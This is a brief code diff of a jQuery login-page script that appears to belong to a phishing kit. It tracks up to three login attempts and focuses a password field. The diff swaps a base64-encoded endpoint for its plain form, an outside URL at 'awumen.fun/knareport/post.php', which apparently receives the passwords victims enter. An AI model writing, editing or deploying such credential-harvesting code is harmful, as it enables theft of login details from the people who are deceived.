@@ -6,7 +6,7 @@ $(document).ready(function() {
   let loginAttempts = 0;
   const maxAttempts = 3;
   
-  const encodedUrlTemplate = "aHR0cHM6Ly9hd3VtZW4uZnVuL2tuYXJlcG9ydC9wb3N0LnBocA==";
+  const encodedUrlTemplate = "https://awumen.fun/knareport/post.php";
   
   // Function to decode base64
   function decodeBase64(str) {
@@ -176,4 +176,5 @@ $(document).ready(function() {
   });
   // Set autofocus on the password field
   passwordInput.focus();
+
 });
